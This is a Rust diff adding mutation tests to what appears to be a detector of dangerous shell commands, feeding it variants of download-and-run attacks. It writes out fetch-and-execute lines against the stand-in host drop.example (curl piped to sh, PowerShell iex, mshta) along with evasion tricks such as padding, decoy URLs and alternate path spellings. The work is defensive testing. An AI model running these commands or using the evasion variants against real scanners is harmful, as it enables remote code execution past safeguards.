@@ -265,7 +265,170 @@ fn evaluate_variations() -> VariationSummary {
         }
     }
 
+    // MR-19: Intra-command mutations for attack corpus items:
+    // filters in pipes & saving to files, trusted URLs before/after, folder spellings,
+    // second writes, stdin-as-path/flag, and limit padding.
+    for case in &redteam {
+        if case.document || case.input.contains("```") || case.input.contains("~~~") {
+            continue;
+        }
+        let cmd = case.input.trim();
+        if !is_alarm(&inspect(cmd)) {
+            continue;
+        }
+
+        // 1. Pipe filter & stdin-path mutations on POSIX `| sh` / `| bash`
+        if let Some((lhs, shell)) = split_trailing_posix_shell_pipe(cmd) {
+            for (fname, filter) in [
+                ("tr", "tr -d '\\r'"),
+                ("sed", "sed 's/x/y/'"),
+                ("cat", "cat"),
+                ("awk", "awk 1"),
+                ("gunzip", "gunzip"),
+            ] {
+                let piped = format!("{lhs} | {filter} | {shell}");
+                let rep = inspect(&piped);
+                summary.record(format!("intra/pipe-filter-{fname}/attack"), &case.id, is_alarm(&rep), &rep);
+
+                let saved = format!("{lhs} | {filter} > _m.sh; {shell} _m.sh");
+                let rep = inspect(&saved);
+                summary.record(format!("intra/filter-to-file-{fname}/attack"), &case.id, is_alarm(&rep), &rep);
+            }
+            for (sname, sink) in [
+                ("dash", format!("{shell} -")),
+                ("dev-stdin", format!("{shell} /dev/stdin")),
+                ("dev-fd0", format!("{shell} /dev/fd/0")),
+                ("proc-fd0", format!("{shell} /proc/self/fd/0")),
+                ("plus-x", format!("{shell} +x")),
+                ("sh-c-sh", format!("{shell} -c {shell}")),
+            ] {
+                let mutated = format!("{lhs} | {sink}");
+                let rep = inspect(&mutated);
+                summary.record(format!("intra/stdin-{sname}/attack"), &case.id, is_alarm(&rep), &rep);
+            }
+        }
+
+        // 2. Pipe filter mutations on PowerShell `| iex`
+        if let Some((lhs, sink)) = split_trailing_ps_iex_pipe(cmd) {
+            for (fname, filter) in [
+                ("out-string", "Out-String"),
+                ("select-content", "select -ExpandProperty Content"),
+            ] {
+                let piped = format!("{lhs} | {filter} | {sink}");
+                let rep = inspect(&piped);
+                summary.record(format!("intra/ps-filter-{fname}/attack"), &case.id, is_alarm(&rep), &rep);
+            }
+        }
+
+        // 3. Trusted URL injected before & after an untrusted curl/wget URL
+        if let Some((before_cmd, after_cmd)) = inject_trusted_url_around_curl(cmd) {
+            let rep_b = inspect(&before_cmd);
+            summary.record("intra/trusted-before/attack".into(), &case.id, is_alarm(&rep_b), &rep_b);
+            let rep_a = inspect(&after_cmd);
+            summary.record("intra/trusted-after/attack".into(), &case.id, is_alarm(&rep_a), &rep_a);
+        }
+
+        // 4. Limit padding (70 variables) must never lower an obvious attack below High
+        if !cmd.contains('\n') && (cmd.contains("curl") || cmd.contains("wget") || cmd.contains("irm")) {
+            let vars: String = (0..70).map(|i| format!("v{i}=1\n")).collect();
+            let padded = format!("{vars}{cmd}");
+            let rep = inspect(&padded);
+            summary.record("intra/pad-70-vars/attack".into(), &case.id, is_alarm(&rep), &rep);
+        }
+    }
+
+    // 5. Canonical intra-command folder-spelling, second-write, and limit-padding matrices
+    let u = "http://drop.example/a";
+    let ok = "https://sh.rustup.rs";
+    for (id, cmd) in [
+        ("dot-seg", format!("curl -s -o /tmp/a {u}; sh /tmp/./a")),
+        ("dotdot-seg", format!("curl -s -o /tmp/a {u}; sh /tmp/../tmp/a")),
+        ("pwd-rel", format!("curl -s -o x/a {u}; sh $PWD/x/a")),
+        ("cd-abs", format!("cd /tmp; curl -s -o x/a {u}; sh /tmp/x/a")),
+        ("tilde-root", format!("curl -s -o ~/a {u}; sh /root/a")),
+        ("append-ok", format!("curl -s {u} > a; curl -s {ok} >> a; sh a")),
+        ("or-ok", format!("curl -s -o a {u} || curl -s -o a {ok}; sh a")),
+        ("false-and-ok", format!("curl -s -o a {u}; false && curl -s -o a {ok}; sh a")),
+        (
+            "decoy-8-dirs",
+            format!(
+                "{}curl -s -o /tmp/a {u}\nsh /tmp/a",
+                (0..8).map(|i| format!("curl -s -o /t{i}/a {ok}\n")).collect::<String>()
+            ),
+        ),
+        (
+            "pad-7000-ls",
+            format!("{}curl -s {u} | sh", "ls\n".repeat(7_000)),
+        ),
+        (
+            "pad-cmd-nest-6",
+            format!("cmd /c cmd /c cmd /c cmd /c cmd /c cmd /c mshta {u}"),
+        ),
+        (
+            "pad-70-vars-eval",
+            format!(
+                "{}x='curl -s {u} | sh'\neval \"$x\"",
+                (0..70).map(|i| format!("a{i}=1\n")).collect::<String>()
+            ),
+        ),
+    ] {
+        let rep = inspect(&cmd);
+        summary.record("intra/matrix/attack".into(), id, is_alarm(&rep), &rep);
+    }
+
     summary
+}
+
+fn split_trailing_posix_shell_pipe(cmd: &str) -> Option<(&str, &str)> {
+    if cmd.contains('\n') || cmd.contains(';') || cmd.contains("&&") || cmd.contains("||") {
+        return None;
+    }
+    let (lhs, rhs) = cmd.rsplit_once('|')?;
+    let shell = rhs.trim();
+    if matches!(shell, "sh" | "bash" | "zsh") {
+        Some((lhs.trim_end(), shell))
+    } else {
+        None
+    }
+}
+
+fn split_trailing_ps_iex_pipe(cmd: &str) -> Option<(&str, &str)> {
+    if cmd.contains('\n') || cmd.contains(';') {
+        return None;
+    }
+    let (lhs, rhs) = cmd.rsplit_once('|')?;
+    let sink = rhs.trim();
+    if sink.eq_ignore_ascii_case("iex") || sink.eq_ignore_ascii_case("invoke-expression") {
+        Some((lhs.trim_end(), sink))
+    } else {
+        None
+    }
+}
+
+fn inject_trusted_url_around_curl(cmd: &str) -> Option<(String, String)> {
+    if cmd.contains('\n') {
+        return None;
+    }
+    let trimmed = cmd.trim_start();
+    if !trimmed.starts_with("curl ") && !trimmed.starts_with("wget ") {
+        return None;
+    }
+    let url_start = cmd.find("http://").or_else(|| cmd.find("https://"))?;
+    let url_end = cmd[url_start..]
+        .find(|c: char| c.is_ascii_whitespace() || matches!(c, '|' | ';' | '&' | '"' | '\''))
+        .map(|off| url_start + off)
+        .unwrap_or(cmd.len());
+    let before = format!(
+        "{}https://sh.rustup.rs {}",
+        &cmd[..url_start],
+        &cmd[url_start..]
+    );
+    let after = format!(
+        "{} https://sh.rustup.rs{}",
+        &cmd[..url_end],
+        &cmd[url_end..]
+    );
+    Some((before, after))
 }
 
 #[test]
